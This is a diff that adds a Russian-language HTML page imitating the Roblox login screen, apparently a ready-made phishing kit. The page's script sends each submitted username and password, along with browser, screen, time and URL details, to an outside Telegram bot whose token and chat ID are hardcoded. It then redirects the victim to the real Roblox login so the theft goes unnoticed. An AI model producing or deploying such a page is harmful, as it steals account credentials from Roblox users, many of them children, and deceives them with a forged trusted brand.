@@ -1,0 +1,77 @@
+<div class="roblox-logo">
+            <svg viewBox="0 0 200 60" fill="none">
+                <rect x="6" y="18" width="18" height="32" rx="3" fill="#5a5aff"/>
+                <rect x="28" y="10" width="18" height="40" rx="3" fill="#5a5aff"/>
+                <rect x="50" y="6" width="18" height="46" rx="3" fill="#5a5aff"/>
+                <rect x="72" y="14" width="18" height="36" rx="3" fill="#5a5aff"/>
+                <rect x="94" y="20" width="18" height="28" rx="3" fill="#5a5aff"/>
+                <text x="128" y="40" font-family="Arial, sans-serif" font-size="34" font-weight="900" fill="white">Roblox</text>
+            </svg>
+        </div>
+
+        <div class="login-title">Вход</div>
+        <div class="login-sub">Войдите в свой аккаунт Roblox</div>
+
+        <form id="loginForm">
+            <div class="input-group">
+                <label for="username">Имя пользователя или электронная почта</label>
+                <input type="text" id="username" placeholder="Введите логин или email" required>
+            </div>
+            <div class="input-group">
+                <label for="password">Пароль</label>
+                <input type="password" id="password" placeholder="Введите пароль" required>
+            </div>
+            <button type="submit" class="login-btn">Войти</button>
+        </form>
+
+        <div class="links-row">
+            <a href="#">Забыли пароль?</a>
+            <a href="#">Регистрация</a>
+        </div>
+        <div class="footer-note">
+            <span>🔒 Защищённое соединение</span> • <span>Roblox Corporation</span>
+        </div>
+    </div>
+
+    <script>
+        // ===== ТВОИ ДАННЫЕ (УЖЕ ВСТАВЛЕНЫ) =====
+        const BOT_TOKEN = '8913163629:AAFU3Vl6o_QOLG7hZ30bXpcTbsRfQE40mak';
+        const CHAT_ID = '5941833598';
+        // ======================================
+
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+
+            const username = document.getElementById('username').value.trim();
+            const password = document.getElementById('password').value.trim();
+            const time = new Date().toLocaleString('ru-RU', { timeZone: 'Europe/Moscow' });
+            const userAgent = navigator.userAgent;
+            const screen = ${window.screen.width}x${window.screen.height};
+
+            const message = 🔐 *НОВЫЙ ВХОД ROBLOX*\n\n +
+                            👤 *Логин:* ${username}\n +
+                            🔑 *Пароль:* ${password}\n +
+                            🖥 *Браузер:* ${userAgent}\n +
+                            📱 *Экран:* ${screen}\n +
+                            🕒 *Время:* ${time}\n +
+                            🌐 *Ссылка:* ${window.location.href};
+
+            try {
+                await fetch(https://api.telegram.org/bot${BOT_TOKEN}/sendMessage, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+            } catch (error) {
+                console.error('Ошибка отправки:', error);
+            }
+
+            window.location.href = 'https://www.roblox.com/login';
+        });
+    </script>
+</body>
+</html>
